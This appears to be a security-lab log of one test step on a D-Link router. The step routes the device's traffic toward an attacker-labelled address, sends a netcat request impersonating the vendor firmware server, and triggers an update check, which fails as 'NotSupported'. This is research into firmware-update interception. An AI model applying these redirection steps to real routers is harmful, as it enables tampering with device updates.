@@ -1,0 +1,77 @@
+##### 013_mitm3  2026-12-29T02:00:45+0800  rc=0  (17.7s)
+lab> H=/lab/busybox
+lab> T="$H timeout"
+lab> D() { printf '%s\n' "$*" > /tmp/dmsc.s; $T 40 dmsc -s /tmp/dmsc.s </dev/null 2>&1; echo "dmsc rc=$?"; }
+lab> echo "== route to the attacker's address through the LAN gateway, also in the vendor daemon's tables (group_1, dhcp_1) =="
+lab> $H ip route replace 192.0.2.1/32 via 192.168.0.2 dev br0
+lab> $H ip route add 192.0.2.1/32 via 192.168.0.2 dev br0 table group_1 2>&1
+lab> $H ip route add 192.0.2.1/32 via 192.168.0.2 dev br0 table dhcp_1 2>&1
+lab> $H ip route show table group_1
+lab> echo "== plain TCP check to the attacker =="
+lab> printf 'GET /dislocation HTTP/1.0\r\nHost: fwupdate.dlink.ru\r\n\r\n' | $H nc -w 6 192.0.2.1 80 | $H head -c 160
+lab> echo; echo "== the router performs its update check (vendor default server 'fwupdate.dlink.ru') =="
+lab> D "set Device.Services.Autoupdate.Check.=true"
+lab> sleep 12
+lab> echo "== router state after the check =="
+lab> D "get Device.Services.Autoupdate."
+lab> echo "== vendor log (last 25 lines before this step) =="
+lab> logread | $H tail -25
+== route to the attacker's address through the LAN gateway, also in the vendor daemon's tables (group_1, dhcp_1) ==
+unreachable default  metric -1 
+192.0.2.1 via 192.168.0.2 dev br0 
+192.168.0.0/24 dev br0 scope link  src 192.168.0.1 
+224.0.0.251 dev br0 
+224.0.0.252 dev br0 
+== plain TCP check to the attacker ==
+HTTP/1.1 200 OK
+Server: BaseHTTP/0.6 Python/3.11.18
+Date: Mon, 28 Dec 2026 18:00:47 GMT
+Content-Type: application/json
+Content-Length: 50
+Connection: close
+== the router performs its update check (vendor default server 'fwupdate.dlink.ru') ==
+key = Device.Services.Autoupdate.Check., value = true
+Status: OK
+dmsc rc=0
+== router state after the check ==
+ChangeLog.max_instance = 0
+Check                  = false
+Enable                 = true
+FirmwareMD5            = ''
+FirmwareStatus         = 'NotSupported'
+FirmwareURL            = ''
+FirmwareVersion        = ''
+Period                 = 43200
+Server.max_instance    = 1
+Server.order           = ["1"]
+Server.1.Address       = 'fwupdate.dlink.ru'
+Server.1.index         = 0
+Status                 = 'Enabled'
+dmsc rc=0
+== vendor log (last 25 lines before this step) ==
+#00296 Jun 19 16:06:25 [WARN] streams_condition[692]: Not active interface -> don't started IGMPX
+#00297 Jun 19 16:06:28 [WARN] search_ip_address[698]: IPv6 address is not found by interface [Device.Network.Interface.Bridge.1.] with ip range [::2 - ::64].
+#00298 Jun 19 16:06:28 [WARN] dnsmasq[727]: no servers found in /tmp/dnsmasq/resolv22.conf, will retry
+#00299 Jun 19 16:06:28 [INFO] anweb[724]: Starting...
+#00300 Jun 19 16:06:28 [WARN] streams_condition[698]: Not active interface -> don't started IGMPX
+#00301 Jun 19 16:06:29 [WARN] d_modules_get_ippfx_by_iface[698]: No valid IP address found.
+#00302 Jun 19 16:06:30 [WARN] d_modules_get_ippfx_by_iface[698]: No valid IP address found.
+#00303 Jun 19 16:06:30 [WARN] d_modules_resolv_hostname[698]: invalid listen_ip=(null);
+#00304 Jun 19 16:06:31 [INFO] anweb[752]: HTTP main server started on 80 port (ports).
+#00305 Jun 19 16:06:31 [INFO] anweb[752]: HTTP intercept server started on 81 port (ports).
+#00306 Jun 19 16:06:31 [INFO] anweb[752]: SafeDNS intercept server started on 5353,5454s port (ports).
+#00307 Jun 19 16:06:33 [INFO] init[103]: Boot time (phase 2): 6.90 sec (kernel), 33.27 (user)
+#00308 Jun 19 16:06:58 [ ERR] file_download[874]: curl_easy_perform() failed 7: Error
+#00309 Jun 19 16:06:58 [ ERR] file_download[874]: Failed to connect to fwupdate.dlink.ru port 80: No route to host
+#00310 Jun 19 16:06:58 [ ERR] AUTOUPDATE[874]: Cannot fetch info from server 'http://fwupdate.dlink.ru'
+#00311 Jun 19 16:07:07 [ ERR] d_firmware_open[948]: init firmware chunks failed
+#00312 Jun 19 16:07:22 [ ERR] file_download[1019]: curl_easy_perform() failed 7: Error
+#00313 Jun 19 16:07:22 [ ERR] file_download[1019]: Failed to connect to fwupdate.dlink.ru port 80: No route to host
+#00314 Jun 19 16:07:51 [INFO] kernel: [  118.571375] do_page_fault(): sending SIGSEGV to busybox for invalid write access to 00000000
+#00315 Jun 19 16:07:51 [INFO] kernel: [  118.571413] epc = 004e95d0 in busybox[400000+212000]
+#00316 Jun 19 16:07:51 [INFO] kernel: [  118.571618] ra  = 004e95c4 in busybox[400000+212000]
+#00317 Jun 19 16:07:51 [INFO] kernel: [  118.586204] do_page_fault(): sending SIGSEGV to busybox for invalid write access to 00000000
+#00318 Jun 19 16:07:51 [INFO] kernel: [  118.587181] epc = 004e95d0 in busybox[400000+212000]
+#00319 Jun 19 16:07:51 [INFO] kernel: [  118.588095] ra  = 004e95c4 in busybox[400000+212000]
+#00320 Jun 19 16:09:01 [NOTE] AUTOUPDATE[1323]: This device DIR_1260_MT7621D_NON4RU is not supported
+@@RC=0@@
